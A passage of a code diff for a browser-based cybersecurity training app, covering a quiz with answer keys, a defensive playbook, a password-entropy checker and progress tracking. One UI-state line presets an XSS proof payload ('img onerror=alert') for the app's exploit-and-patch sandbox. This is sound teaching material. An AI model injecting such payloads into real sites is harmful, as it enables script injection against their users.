+      { id: 'postmortem', label: 'Conduct blameless post-incident review & harden detections' },
+      { id: 'isolate', label: 'Isolate affected host (fin-ws-044) from the corporate network' },
+      { id: 'block', label: 'Block malicious IPs and domains at firewall / DNS sinkhole' },
+      { id: 'preserve', label: 'Preserve volatile memory, EDR telemetry & log evidence' },
+    ];
+
+    // 5. QUIZ QUESTIONS
+    const QUIZ_QUESTIONS = [
+      {
+        id: 'q1', domain: 'Auth & Crypto', difficulty: 'Foundations',
+        prompt: 'Which password hashing approach is recommended for storing user passwords in a modern backend database?',
+        options: ['Unsalted SHA-256', 'Argon2id (or bcrypt/scrypt) with a unique per-user salt', 'AES-256 encryption with a shared static key', 'MD5 hashed twice'],
+        answer: 1,
+        explain: 'Memory-hard, intentionally slow adaptive KDFs like Argon2id with unique per-user salts dramatically increase the cost of offline GPU brute-force attacks. Fast hashes (MD5/SHA-256) can be cracked billions of times per second.',
+      },
+      {
+        id: 'q2', domain: 'Phishing & Social Eng', difficulty: 'Foundations',
+        prompt: 'An email claims to be from your CEO asking to urgently buy gift cards. Its headers show SPF=PASS and DKIM=PASS for gmail.com. What does that mean?',
+        options: ['It is definitely authentic because SPF and DKIM passed.', 'It only proves Gmail sent the message—not that it came from your corporate domain.', 'Your email gateway failed to scan attachments.', 'DMARC automatically verified the CEO’s identity.'],
+        answer: 1,
+        explain: 'SPF and DKIM validate the sending domain (gmail.com), not whether the display name belongs to your real executive. Always check the actual domain and verify urgent financial requests out of band.',
+      },
+      {
+        id: 'q3', domain: 'Web App Security', difficulty: 'Foundations',
+        prompt: 'What is the primary defense against SQL Injection (SQLi)?',
+        options: ['Stripping the word SELECT with a regex', 'Encoding HTML tags before sending JSON', 'Using parameterized queries (prepared statements)', 'Hiding database error messages'],
+        answer: 2,
+        explain: 'Parameterized queries separate SQL code from untrusted data so user input can never alter the query structure. Hiding errors is good defense-in-depth, but not a fix for SQLi.',
+      },
+      {
+        id: 'q4', domain: 'Auth & Crypto', difficulty: 'Practitioner',
+        prompt: 'Which MFA method is intrinsically resistant to real-time Adversary-in-the-Middle (AiTM) phishing proxies?',
+        options: ['SMS one-time passcode', '6-digit TOTP authenticator code', 'Simple Approve/Deny push prompt', 'FIDO2 / WebAuthn Passkey'],
+        answer: 3,
+        explain: 'FIDO2/WebAuthn binds the cryptographic challenge to the browser’s exact origin domain. A phishing proxy on a fake domain cannot replay the signature.',
+      },
+      {
+        id: 'q5', domain: 'Web App Security', difficulty: 'Practitioner',
+        prompt: 'An API endpoint GET /api/v1/orders/5012 returns another customer’s order when you change 5012 to 5013 while logged in. What vulnerability is this?',
+        options: ['Cross-Site Request Forgery (CSRF)', 'Broken Object Level Authorization (IDOR / BOLA)', 'Server-Side Request Forgery (SSRF)', 'Clickjacking'],
+        answer: 1,
+        explain: 'IDOR/BOLA occurs when an API relies on a user-supplied resource ID without checking on the server whether the authenticated user owns or has permission for that specific record.',
+      },
+      {
+        id: 'q6', domain: 'Network & Cloud', difficulty: 'Foundations',
+        prompt: 'According to the Principle of Least Privilege in IAM, how should a microservice access an S3/object storage bucket?',
+        options: ['Assign AdministratorAccess to avoid future deployment errors', 'Share one root API key across all microservices', 'Grant only the specific actions (e.g., GetObject) on the exact bucket/prefix needed', 'Make the bucket public-read with an obscure name'],
+        answer: 2,
+        explain: 'Least privilege limits the blast radius if a service or credential is compromised. Obscure bucket names offer zero real security.',
+      },
+      {
+        id: 'q7', domain: 'Incident Response', difficulty: 'Practitioner',
+        prompt: 'You discover an active ransomware staging host inside your office subnet. What is the BEST immediate containment action?',
+        options: ['Immediately reboot and format the hard drive before alerting anyone', 'Network-isolate the host while preserving logs and memory artifacts', 'Delete all firewall logs to stop the attacker reading them', 'Reply to the attacker to negotiate a timeline'],
+        answer: 1,
+        explain: 'Network isolation halts lateral movement and exfiltration immediately while preserving volatile evidence needed for scoping, recovery, and legal/insurance reporting.',
+      },
+      {
+        id: 'q8', domain: 'Web App Security', difficulty: 'Practitioner',
+        prompt: 'Which HTTP response header helps mitigate Cross-Site Scripting (XSS) by restricting which script sources the browser may execute?',
+        options: ['Content-Security-Policy (CSP)', 'Accept-Encoding', 'Access-Control-Max-Age', 'X-Powered-By'],
+        answer: 0,
+        explain: 'CSP acts as a strong defense-in-depth layer by blocking inline or untrusted third-party scripts even if an injection flaw exists.',
+      },
+      {
+        id: 'q9', domain: 'Network & Cloud', difficulty: 'Advanced',
+        prompt: 'Why is a sudden surge of long, high-entropy DNS TXT queries to an unknown external domain concerning?',
+        options: ['It usually indicates normal browser caching', 'It can indicate DNS tunneling used for covert command-and-control or data exfiltration', 'DNS TXT records are strictly encrypted and harmless', 'It means TLS certificates are renewing cleanly'],
+        answer: 1,
+        explain: 'Attackers encode payloads or stolen data inside DNS subdomain labels and TXT responses because outbound port 53 is often loosely monitored.',
+      },
+      {
+        id: 'q10', domain: 'Phishing & Social Eng', difficulty: 'Practitioner',
+        prompt: 'What does a DMARC record with p=reject instruct receiving mail servers to do when SPF and DKIM alignment both fail?',
+        options: ['Silently deliver the email with no warning', 'Delay delivery by 24 hours', 'Reject the spoofed email at the mail gateway', 'Forward a copy to the sender’s ISP'],
+        answer: 2,
+        explain: 'DMARC p=reject provides the strongest spoofing protection by telling receiving servers to drop unaligned mail pretending to come from your domain.',
+      },
+      {
+        id: 'q11', domain: 'Incident Response', difficulty: 'Advanced',
+        prompt: 'In the PICERL incident response lifecycle, what does the final "L" represent?',
+        options: ['Lockdown', 'Lessons Learned', 'Log Rotation', 'Lateral Movement'],
+        answer: 1,
+        explain: 'PICERL stands for Preparation, Identification, Containment, Eradication, Recovery, and Lessons Learned (blameless review to improve defenses).',
+      },
+      {
+        id: 'q12', domain: 'Auth & Crypto', difficulty: 'Advanced',
+        prompt: 'Which cookie attribute combination best protects a session ID from both JavaScript theft (XSS) and cross-site request forgery (CSRF)?',
+        options: ['Domain=*; Path=/', 'HttpOnly; Secure; SameSite=Lax (or Strict)', 'Max-Age=9999999; HttpOnly=false', 'No attributes; store token in localStorage instead'],
+        answer: 1,
+        explain: 'HttpOnly blocks document.cookie reads from XSS, Secure restricts transmission to HTTPS, and SameSite=Lax/Strict mitigates cross-site cookie attachment (CSRF).',
+      },
+    ];
+
+    // 6. PLAYBOOK REFERENCE
+    const PLAYBOOK_ITEMS = [
+      { category: 'OWASP Fixes', title: 'SQL Injection Prevention', tag: 'A03:2021', summary: 'Use parameterized queries / prepared statements. Never interpolate user strings into SQL.', snippet: "db.query('SELECT id, email FROM users WHERE email = $1', [email]);" },
+      { category: 'OWASP Fixes', title: 'XSS Output Encoding', tag: 'A03:2021', summary: 'Render untrusted data with textContent or framework auto-escaping. Avoid raw innerHTML / dangerouslySetInnerHTML.', snippet: 'el.textContent = userInput; // Treats HTML as inert text' },
+      { category: 'OWASP Fixes', title: 'IDOR / Object Auth Check', tag: 'A01:2021', summary: 'Enforce ownership or RBAC checks on every database query using the verified session user ID.', snippet: "WHERE invoice_id = $1 AND tenant_id = $2 // session tenant" },
+      { category: 'HTTP Headers', title: 'Content-Security-Policy', tag: 'Defense', summary: 'Restricts script, style, and connection origins to curb XSS and data exfiltration.', snippet: "Content-Security-Policy: default-src 'self'; object-src 'none';" },
+      { category: 'HTTP Headers', title: 'Strict-Transport-Security', tag: 'TLS', summary: 'Forces browsers to use HTTPS for all future requests, preventing SSL-strip downgrades.', snippet: 'Strict-Transport-Security: max-age=31536000; includeSubDomains' },
+      { category: 'HTTP Headers', title: 'Cookie Hardening', tag: 'Session', summary: 'Combine HttpOnly, Secure, and SameSite on all authentication cookies.', snippet: 'Set-Cookie: sid=...; HttpOnly; Secure; SameSite=Lax; Path=/' },
+      { category: 'Auth Standards', title: 'Password Storage (KDF)', tag: 'NIST / OWASP', summary: 'Use Argon2id (preferred) or bcrypt with a random per-user salt. Never use MD5, SHA-1, or fast unsalted SHA-256.', snippet: 'Argon2id: m=19456 KiB, t=2 iterations, p=1 lane' },
+      { category: 'Auth Standards', title: 'Passkey / MFA Hierarchy', tag: 'Identity', summary: 'Tier 1: FIDO2/Passkeys (phishing-resistant). Tier 2: TOTP app / number-match push. Avoid SMS where feasible.', snippet: 'Require phishing-resistant MFA for admin & billing consoles.' },
+      { category: 'Incident Response', title: 'PICERL Response Framework', tag: 'Blue Team', summary: 'Prepare -> Identify -> Contain -> Eradicate -> Recover -> Lessons Learned.', snippet: 'Isolate first, preserve evidence, rotate secrets, then rebuild.' },
+      { category: 'Ports & Protocols', title: 'High-Risk Service Ports', tag: 'Network', summary: 'Never expose SSH (22), RDP (3389), SMB (445), or DB ports (3306, 5432, 6379, 27017) directly to the public internet.', snippet: 'Use VPN / Zero-Trust Identity Proxy + strict firewall allowlists.' },
+    ];
+
+    const BADGES = [
+      { id: 'first_xp', title: 'First Signal', desc: 'Earn your first training XP', check: (s) => s.xp > 0 },
+      { id: 'phish_hunter', title: 'Phish Hunter', desc: 'Complete all 6 inbox inspections', check: (s) => Object.keys(s.phishing).length >= PHISHING_EMAILS.length },
+      { id: 'pass_smith', title: 'Crypto Smith', desc: 'Build a 70+ bit password & pass 2 MFA scenarios', check: (s) => s.auth.strongTested && Object.values(s.auth.mfaSolved).filter(Boolean).length >= 2 },
+      { id: 'owasp_fixer', title: 'Patch Master', desc: 'Exploit & remediate all 4 OWASP sandbox labs', check: (s) => s.owasp.sqliFixed && s.owasp.xssFixed && s.owasp.idorFixed && s.owasp.secretsDone },
+      { id: 'siem_analyst', title: 'Log Detective', desc: 'Flag all 5 malicious IOCs in SIEM Triage', check: (s) => s.siem.solved },
+      { id: 'quiz_ace', title: 'Readiness Ace', desc: 'Score 80%+ on the full assessment', check: (s) => s.quiz.bestPct >= 80 && s.quiz.completed },
+    ];
+
+    // =========================================================
+    // STATE MANAGEMENT (localStorage safe)
+    // =========================================================
+    function defaultState() {
+      return {
+        xp: 0,
+        streak: 0,
+        bestStreak: 0,
+        dailyAnswered: false,
+        phishing: {}, // { [emailId]: { correct, verdict, foundClues } }
+        auth: {
+          strongTested: false,
+          mfaSolved: {}, // { [id]: true }
+        },
+        owasp: {
+          sqliExploited: false,
+          sqliFixed: false,
+          xssExploited: false,
+          xssFixed: false,
+          idorExploited: false,
+          idorFixed: false,
+          secretsDone: false,
+        },
+        siem: {
+          flagged: [],
+          submitted: false,
+          solved: false,
+          containmentDone: false,
+        },
+        quiz: {
+          answers: {}, // { [qid]: selectedIndex }
+          completed: false,
+          bestPct: 0,
+        },
+      };
+    }
+
+    function loadState() {
+      try {
+        const raw = localStorage.getItem(STORAGE_KEY);
+        if (!raw) return defaultState();
+        const parsed = JSON.parse(raw);
+        const def = defaultState();
+        return {
+          ...def,
+          ...parsed,
+          auth: { ...def.auth, ...(parsed.auth || {}) },
+          owasp: { ...def.owasp, ...(parsed.owasp || {}) },
+          siem: { ...def.siem, ...(parsed.siem || {}) },
+          quiz: { ...def.quiz, ...(parsed.quiz || {}) },
+        };
+      } catch {
+        return defaultState();
+      }
+    }
+
+    let state = loadState();
+
+    // Ephemeral UI state
+    let ui = {
+      tab: 'overview',
+      // Phishing
+      phishSelectedId: PHISHING_EMAILS[0].id,
+      phishMobileDetail: false,
+      phishShowHeaders: false,
+      phishHoverUrl: '',
+      phishDraftClues: {}, // { [emailId]: Set }
+      // Auth
+      pwInput: 'Acme2026!',
+      pwVisible: true,
+      pwWords: 4,
+      pwSep: '-',
+      pwNum: true,
+      pwGenerated: '',
+      mfaIdx: 0,
+      mfaFeedback: null,
+      // OWASP
+      owaspSub: 'sqli',
+      sqliUser: '',
+      sqliPass: '',
+      sqliSafeMode: false,
+      sqliResult: null,
+      xssInput: '<img src=x onerror=alert("XSS")>',
+      xssSafeMode: false,
+      xssResult: null,
+      idorId: '1042',
+      idorSafeMode: false,
+      idorResult: null,
+      secretSelectedLines: [],
+      secretChecked: false,
+      // SIEM
+      siemSev: 'ALL',
+      siemSrc: 'ALL',
+      siemContainOrder: [],
+      siemContainFeedback: null,
+      // Quiz
+      quizIdx: 0,
+      quizReview: false,
+      // Playbook
+      playbookCat: 'All',
+      playbookSearch: '',
+      // Daily challenge
+      dailyIdx: new Date().getDate() % QUIZ_QUESTIONS.length,
+      dailyChoice: null,
+    };
+
+    function saveState() {
+      try {
+        localStorage.setItem(STORAGE_KEY, JSON.stringify(state));
+      } catch {
+        // Sandboxed storage unavailable; state remains in memory
+      }
+    }
+
+    function addXp(amount, reason, isCorrectStreak = null) {
+      state.xp += amount;
+      if (isCorrectStreak === true) {
+        state.streak += 1;
+        state.bestStreak = Math.max(state.bestStreak, state.streak);
+      } else if (isCorrectStreak === false) {
+        state.streak = 0;
+      }
+      saveState();
+      updateHeader();
+      if (amount > 0) showToast(`+${amount} XP — ${reason}`, 'success');
+    }
+
+    function getRank(xp) {
+      let current = RANKS[0];
+      let next = RANKS[1] || null;
+      for (let i = 0; i < RANKS.length; i++) {
+        if (xp >= RANKS[i].minXp) {
+          current = RANKS[i];
+          next = RANKS[i + 1] || null;
+        }
+      }
+      const pct = next ? clamp(((xp - current.minXp) / (next.minXp - current.minXp)) * 100, 0, 100) : 100;
+      return { current, next, pct };
+    }
+
+    function getDomainStats() {
+      const phishDone = Object.keys(state.phishing).length;
+      const phishPct = Math.round((phishDone / PHISHING_EMAILS.length) * 100);
+
+      const mfaDone = Object.values(state.auth.mfaSolved).filter(Boolean).length;
+      const authDone = (state.auth.strongTested ? 1 : 0) + mfaDone;
+      const authTotal = 1 + MFA_SCENARIOS.length;
+      const authPct = Math.round((authDone / authTotal) * 100);
+
+      const owaspDone = ['sqliFixed', 'xssFixed', 'idorFixed', 'secretsDone'].filter((k) => state.owasp[k]).length;
+      const owaspPct = Math.round((owaspDone / 4) * 100);
+
+      const siemDone = (state.siem.solved ? 1 : 0) + (state.siem.containmentDone ? 1 : 0);
+      const siemPct = Math.round((siemDone / 2) * 100);
+
+      const quizDone = Object.keys(state.quiz.answers).length;
+      const quizPct = Math.round((quizDone / QUIZ_QUESTIONS.length) * 100);
+
+      const overall = Math.round((phishPct + authPct + owaspPct + siemPct + quizPct) / 5);
+
+      return {
+        overall,
+        domains: [
+          { id: 'phishing', label: 'Phishing & Social Eng', pct: phishPct, done: `${phishDone}/${PHISHING_EMAILS.length}`, color: 'var(--chart-1)' },
+          { id: 'auth', label: 'Auth & Password Forge', pct: authPct, done: `${authDone}/${authTotal}`, color: 'var(--chart-2)' },
+          { id: 'owasp', label: 'OWASP Top 10 Sandbox', pct: owaspPct, done: `${owaspDone}/4`, color: 'var(--chart-3)' },
+          { id: 'siem', label: 'SIEM Log Triage', pct: siemPct, done: `${siemDone}/2`, color: 'var(--chart-4)' },
+          { id: 'quiz', label: 'Readiness Assessment', pct: quizPct, done: `${quizDone}/${QUIZ_QUESTIONS.length}`, color: 'var(--chart-5)' },
+        ],
+      };
+    }
+
+    // =========================================================
+    // ICONS (Clean minimal inline SVGs)
+    // =========================================================
+    function icon(name, size = 15) {
+      const p = `width="${size}" height="${size}" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.9" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"`;
+      switch (name) {
+        case 'home': return `<svg ${p}><path d="M3 10.5 12 3l9 7.5V20a1 1 0 0 1-1 1h-5v-6H9v6H4a1 1 0 0 1-1-1z"/></svg>`;
+        case 'mail': return `<svg ${p}><rect x="2" y="4" width="20" height="16" rx="2"/><path d="m22 7-10 6L2 7"/></svg>`;
+        case 'key': return `<svg ${p}><circle cx="7.5" cy="15.5" r="5.5"/><path d="m21 2-9.6 9.6"/><path d="m15.5 7.5 3 3"/></svg>`;
+        case 'code': return `<svg ${p}><polyline points="16 18 22 12 16 6"/><polyline points="8 6 2 12 8 18"/></svg>`;
+        case 'activity': return `<svg ${p}><polyline points="22 12 18 12 15 21 9 3 6 12 2 12"/></svg>`;
+        case 'check': return `<svg ${p}><path d="M9 11l3 3L22 4"/><path d="M21 12v7a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2V5a2 2 0 0 1 2-2h11"/></svg>`;
+        case 'book': return `<svg ${p}><path d="M4 19.5A2.5 2.5 0 0 1 6.5 17H20"/><path d="M6.5 2H20v20H6.5A2.5 2.5 0 0 1 4 19.5v-15A2.5 2.5 0 0 1 6.5 2z"/></svg>`;
+        case 'shield': return `<svg ${p}><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/></svg>`;
+        case 'arrow': return `<svg ${p}><path d="M5 12h14"/><path d="m12 5 7 7-7 7"/></svg>`;
+        case 'back': return `<svg ${p}><path d="M19 12H5"/><path d="m12 19-7-7 7-7"/></svg>`;
+        case 'copy': return `<svg ${p}><rect x="9" y="9" width="13" height="13" rx="2"/><path d="M5 15H4a2 2 0 0 1-2-2V4a2 2 0 0 1 2-2h9a2 2 0 0 1 2 2v1"/></svg>`;
+        case 'refresh': return `<svg ${p}><path d="M3 12a9 9 0 0 1 9-9 9.75 9.75 0 0 1 6.74 2.74L21 8"/><path d="M21 3v5h-5"/><path d="M21 12a9 9 0 0 1-9 9 9.75 9.75 0 0 1-6.74-2.74L3 16"/><path d="M8 16H3v5"/></svg>`;
+        case 'alert': return `<svg ${p}><path d="m21.73 18-8-14a2 2 0 0 0-3.48 0l-8 14A2 2 0 0 0 4 21h16a2 2 0 0 0 1.73-3Z"/><path d="M12 9v4"/><path d="M12 17h.01"/></svg>`;
+        default: return '';
+      }
+    }
+
+    // =========================================================
+    // PASSWORD ENTROPY ENGINE
+    // =========================================================
+    const COMMON_WORDS = ['password', 'qwerty', 'admin', 'welcome', 'dragon', 'letmein', 'monkey', 'abc123', 'iloveyou', 'master', 'shadow', 'sunshine', 'football', 'acme', 'summer', 'winter', 'spring', 'secret', 'login', 'pass', 'test'];
+    const DICE_WORDS = [
+      'amber','anchor','atlas','aurora','badge','balsa','beacon','birch','bison','cipher',
+      'cedar','cobalt','comet','coral','crane','delta','drift','ember','falcon','fable',
+      'fjord','flint','forest','frost','glacier','granite','harbor','hazel','heron','ivory',
+      'juniper','kelp','lantern','larch','linen','lotus','maple','meadow','mesa','nebula',
+      'nectar','oak','onyx','orbit','osprey','otter','pebble','pine','planet','prism',
+      'quartz','raven','ridge','river','saffron','salvo','scout','shield','sierra','signal',
+      'spruce','stone','summit','swift','thistle','timber','topaz','tundra','umber','valley',
+      'vector','verge','willow','yarrow','zenith','zephyr',
+    ];
+
+    function analyzePassword(pw) {
+      if (!pw) {
+        return { entropy: 0, pool: 0, score: 0, label: 'Empty', tone: 'tint-muted', flags: ['Enter a password or passphrase to inspect its resistance.'], hasLower: false, hasUpper: false, hasDigit: false, hasSym: false, crack: [0,0,0,0] };
+      }
+      const hasLower = /[a-z]/.test(pw);
+      const hasUpper = /[A-Z]/.test(pw);
+      const hasDigit = /\d/.test(pw);
+      const hasSym = /[^a-zA-Z0-9]/.test(pw);
+
+      let pool = 0;
+      if (hasLower) pool += 26;
+      if (hasUpper) pool += 26;
+      if (hasDigit) pool += 10;
+      if (hasSym) pool += 33;
+
+      let entropy = pw.length * Math.log2(Math.max(pool, 1));
+      const flags = [];
+
+      // Normalize leet-speak to catch predictable substitutions
+      const normalized = pw.toLowerCase()
+        .replace(/@/g, 'a').replace(/0/g, 'o').replace(/1/g, 'i')
+        .replace(/3/g, 'e').replace(/5/g, 's').replace(/!/g, 'i').replace(/\$/g, 's');
+
+      const hitCommon = COMMON_WORDS.find((w) => normalized.includes(w));
+      if (hitCommon) {
+        entropy *= 0.45;
+        flags.push(`Contains common word/pattern "${hitCommon}" (even with substitutions) — attackers try these first.`);
+      }
+      if (/(19|20)\d{2}/.test(pw)) {
+        entropy -= 10;
+        flags.push('Contains a predictable 4-digit year (19xx/20xx).');
+      }
+      if (/(.)\1{2,}/.test(pw)) {
+        entropy -= 8;
+        flags.push('Contains repeated consecutive characters (e.g., "aaa", "111").');
+      }
+      if (/0123|1234|2345|3456|4567|5678|6789|abcd|qwer|asdf|zxcv/i.test(pw)) {
+        entropy -= 12;
+        flags.push('Contains a keyboard walk or sequential run.');
+      }
+      if (pw.length < 12) {
+        flags.push('Shorter than 12 characters — NIST & OWASP recommend 12–16+ chars (or a 4+ word passphrase).');
+      }
+      if (flags.length === 0 && pw.length >= 16) {
+        flags.push('No common dictionary, year, or sequence patterns detected. Strong length!');
+      }
+
+      entropy = Math.max(0, Math.round(entropy * 10) / 10);
+
+      // Expected guesses = 2^(entropy - 1)
+      const guesses = Math.pow(2, Math.min(entropy - 1, 140));
+      const crack = [
+        guesses / 10,           // Online throttled: 10/sec
+        guesses / 1e3,          // Online unthrottled: 1,000/sec
+        guesses / 1e5,          // Offline slow KDF (Argon2/bcrypt): 100K/sec cluster
+        guesses / 1e11,         // Offline fast hash (MD5/SHA1 GPU rig): 100B/sec
+      ];
+
+      let score = 1, label = 'Very Weak', tone = 'tint-error';
+      if (entropy >= 80) { score = 5; label = 'Excellent'; tone = 'tint-success'; }
+      else if (entropy >= 60) { score = 4; label = 'Strong'; tone = 'tint-success'; }
+      else if (entropy >= 45) { score = 3; label = 'Moderate'; tone = 'tint-warning'; }
+      else if (entropy >= 28) { score = 2; label = 'Weak'; tone = 'tint-error'; }
+
+      return { entropy, pool, score, label, tone, flags, hasLower, hasUpper, hasDigit, hasSym, crack };
+    }
+
+    function generatePassphrase() {
+      const words = [];
+      const arr = new Uint32Array(ui.pwWords + 2);
+      if (window.crypto && window.crypto.getRandomValues) {
+        window.crypto.getRandomValues(arr);
+      } else {
+        for (let i = 0; i < arr.length; i++) arr[i] = Math.floor(Math.random() * 1e9);
+      }
+      for (let i = 0; i < ui.pwWords; i++) {
+        let w = DICE_WORDS[arr[i] % DICE_WORDS.length];
+        if (i === 0) w = w.charAt(0).toUpperCase() + w.slice(1);
+        words.push(w);
+      }
+      let out = words.join(ui.pwSep);
+      if (ui.pwNum) {
+        out += `${ui.pwSep}${arr[ui.pwWords] % 90 + 10}!`;
+      }
+      return out;
+    }
+
+    // =========================================================
+    // HEADER & NAVIGATION RENDER
+    // =========================================================
+    function updateHeader() {
+      const rank = getRank(state.xp);
+      document.getElementById('hdr-rank').textContent = rank.current.name;
+      document.getElementById('hdr-rank-bar').style.width = `${rank.pct}%`;
+      document.getElementById('hdr-xp').textContent = `${state.xp} XP`;
+      document.getElementById('hdr-streak').textContent = String(state.streak);
+      const stats = getDomainStats();
+      document.getElementById('ftr-progress').textContent = `${stats.overall}% overall mastery`;
+    }
+
+    function renderNav() {
+      const nav = document.getElementById('main-nav');
+      nav.innerHTML = NAV_ITEMS.map((item) => {
+        const active = ui.tab === item.id;
+        return `
+          <button
+            type="button"
+            data-nav="${item.id}"
+            class="focus-ring flex items-center gap-1.5 px-3 py-2.5 text-xs sm:text-sm font-medium whitespace-nowrap border-b-2 transition-colors ${
+              active
+                ? 'border-[var(--primary)] text-[var(--primary)]'
+                : 'border-transparent text-[var(--muted-foreground)] hover:text-[var(--foreground)]'
+            }"
+            aria-current="${active ? 'page' : 'false'}"
+          >
+            ${icon(item.icon, 14)}
+            <span>${escapeHtml(item.label)}</span>
+          </button>
+        `;
+      }).join('');
+      nav.querySelectorAll('[data-nav]').forEach((btn) => {
+        btn.addEventListener('click', () => {
+          ui.tab = btn.dataset.nav;
+          render();
+          window.scrollTo({ top: 0, behavior: 'smooth' });
+        });
+      });
+    }
+
+    // =========================================================
+    // VIEW 1: OVERVIEW
+    // =========================================================
+    function renderOverview() {
+      const stats = getDomainStats();
+      const rank = getRank(state.xp);
+      const nextDomain = stats.domains.find((d) => d.pct < 100) || stats.domains[0];
+      const earnedCount = BADGES.filter((b) => b.check(state)).length;
+      const dq = QUIZ_QUESTIONS[ui.dailyIdx];
+
+      // SVG radial progress ring
+      const r = 46;
+      const circ = 2 * Math.PI * r;
+      const offset = circ - (stats.overall / 100) * circ;
+
+      return `
+        <div class="view-enter space-y-5">
+          <!-- Hero Card -->
+          <section class="bg-[var(--card)] border border-[var(--border)] rounded-xl p-5 sm:p-6 flex flex-col md:flex-row md:items-center justify-between gap-6">
+            <div class="space-y-2.5 max-w-2xl">
+              <div class="flex flex-wrap items-center gap-2 text-xs text-[var(--muted-foreground)]">
+                <span class="px-2 py-0.5 rounded border tint-primary font-medium">${escapeHtml(rank.current.name)}</span>
+                <span class="tabular-nums">${rank.next ? `${rank.next.minXp - state.xp} XP to ${escapeHtml(rank.next.name)}` : 'Maximum rank achieved'}</span>
+              </div>
+              <h1 class="text-xl sm:text-2xl font-semibold tracking-tight">Hands-on Cybersecurity Training</h1>
+              <p class="text-sm text-[var(--muted-foreground)] leading-relaxed">
+                Practice real-world defense across phishing forensics, password cryptography, OWASP Top 10 exploitation &amp; patching, SIEM log triage, and readiness assessments—all inside a safe client-side sandbox.
+              </p>
+              <div class="flex flex-wrap items-center gap-2.5 pt-1">
+                <button type="button" data-jump="${nextDomain.id}" class="btn-primary focus-ring text-xs sm:text-sm font-medium px-4 py-2 rounded-lg inline-flex items-center gap-1.5">
+                  <span>${stats.overall === 100 ? 'Review' : 'Continue'}: ${escapeHtml(nextDomain.label)}</span>
+                  ${icon('arrow', 14)}
+                </button>
+                <button type="button" id="btn-reset-open" class="btn-secondary focus-ring text-xs font-medium px-3 py-2 rounded-lg">Reset Progress</button>
+              </div>
+            </div>
+
+            <!-- Overall Progress Ring -->
+            <div class="flex items-center gap-4 shrink-0 border-t md:border-t-0 md:border-l border-[var(--card-border)] pt-4 md:pt-0 md:pl-6">
+              <div class="relative w-28 h-28 flex items-center justify-center">
+                <svg width="112" height="112" viewBox="0 0 112 112" aria-label="Overall mastery ${stats.overall}%">
+                  <circle cx="56" cy="56" r="${r}" fill="none" stroke="var(--border)" stroke-width="8"/>
+                  <circle cx="56" cy="56" r="${r}" fill="none" stroke="var(--primary)" stroke-width="8" stroke-linecap="round"
+                    stroke-dasharray="${circ}" stroke-dashoffset="${offset}" transform="rotate(-90 56 56)" style="transition: stroke-dashoffset 0.45s ease;"/>
+                  <text x="56" y="54" text-anchor="middle" dominant-baseline="central" font-size="22" font-weight="700" fill="var(--foreground)">${stats.overall}%</text>
+                  <text x="56" y="73" text-anchor="middle" font-size="12" fill="var(--muted-foreground)">Mastery</text>
+                </svg>
+              </div>
+              <div class="space-y-1.5 text-xs">
+                <div><span class="text-[var(--muted-foreground)]">Total XP:</span> <strong class="tabular-nums">${state.xp}</strong></div>
+                <div><span class="text-[var(--muted-foreground)]">Best Streak:</span> <strong class="tabular-nums">${state.bestStreak}</strong></div>
+                <div><span class="text-[var(--muted-foreground)]">Badges:</span> <strong class="tabular-nums">${earnedCount}/${BADGES.length}</strong></div>
+                <div><span class="text-[var(--muted-foreground)]">Quiz Best:</span> <strong class="tabular-nums">${state.quiz.completed ? state.quiz.bestPct + '%' : '—'}</strong></div>
+              </div>
+            </div>
+          </section>
+
+          <!-- Training Tracks Grid -->
+          <section class="space-y-3">
+            <h2 class="text-sm font-semibold tracking-tight">Training Labs &amp; Mastery</h2>
+            <div class="grid grid-cols-1 sm:grid-cols-2 lg:grid-cols-3 gap-3.5">
+              ${[
+                { ...stats.domains[0], desc: 'Inspect email headers, hover links, and flag BEC, homoglyphs, and credential harvesters.' },
+                { ...stats.domains[1], desc: 'Analyze password entropy, crack times across 4 threat models, and resist AiTM/SIM-swap attacks.' },
+                { ...stats.domains[2], desc: 'Exploit and patch SQLi, Reflected XSS, IDOR, and hardcoded secret leaks in safe simulations.' },
+                { ...stats.domains[3], desc: 'Filter live SIEM logs, hunt 5 intrusion IOCs, and order the containment playbook.' },
+                { ...stats.domains[4], desc: 'Complete 12 scenario questions across all domains with instant technical explanations.' },
+                { id: 'playbook', label: 'Security Playbook', pct: null, done: `${PLAYBOOK_ITEMS.length} refs`, color: 'var(--chart-6)', desc: 'Searchable quick-reference for OWASP fixes, HTTP headers, KDFs, and PICERL.' },
+              ].map((d) => `
+                <button type="button" data-jump="${d.id}" class="focus-ring text-left bg-[var(--card)] border border-[var(--border)] rounded-xl p-4 flex flex-col justify-between gap-3 transition-colors hover:border-[var(--primary)]">
+                  <div class="space-y-1.5">
+                    <div class="flex items-center justify-between gap-2">
+                      <span class="font-semibold text-sm">${escapeHtml(d.label)}</span>
+                      <span class="text-xs font-mono tabular-nums text-[var(--muted-foreground)]">${escapeHtml(d.done)}</span>
+                    </div>
+                    <p class="text-xs text-[var(--muted-foreground)] leading-relaxed">${escapeHtml(d.desc)}</p>
+                  </div>
+                  ${d.pct !== null ? `
+                    <div class="space-y-1">
+                      <div class="h-1.5 rounded-full bg-[var(--border)] overflow-hidden">
+                        <div class="h-full rounded-full transition-all duration-300" style="width:${d.pct}%; background:${d.color};"></div>
+                      </div>
+                      <div class="flex justify-between text-xs text-[var(--muted-foreground)] tabular-nums">
+                        <span>${d.pct === 100 ? 'Completed' : d.pct > 0 ? 'In progress' : 'Not started'}</span>
+                        <span>${d.pct}%</span>
+                      </div>
+                    </div>
+                  ` : `
+                    <div class="text-xs font-medium text-[var(--link)] inline-flex items-center gap-1">Open reference ${icon('arrow', 12)}</div>
+                  `}
+                </button>
+              `).join('')}
+            </div>
+          </section>
+
+          <!-- Daily Quick Challenge + Badges -->
+          <div class="grid grid-cols-1 lg:grid-cols-5 gap-4">
+            <section class="lg:col-span-3 bg-[var(--card)] border border-[var(--border)] rounded-xl p-4 sm:p-5 space-y-3">
+              <div class="flex items-center justify-between gap-2">
+                <h2 class="text-sm font-semibold">Daily Security Check</h2>
+                <span class="text-xs px-2 py-0.5 rounded border tint-muted">${escapeHtml(dq.domain)}</span>
+              </div>
+              <p class="text-sm leading-relaxed">${escapeHtml(dq.prompt)}</p>
+              <div class="grid grid-cols-1 gap-2">
+                ${dq.options.map((opt, idx) => {
+                  const chosen = ui.dailyChoice === idx;
+                  const revealed = ui.dailyChoice !== null;
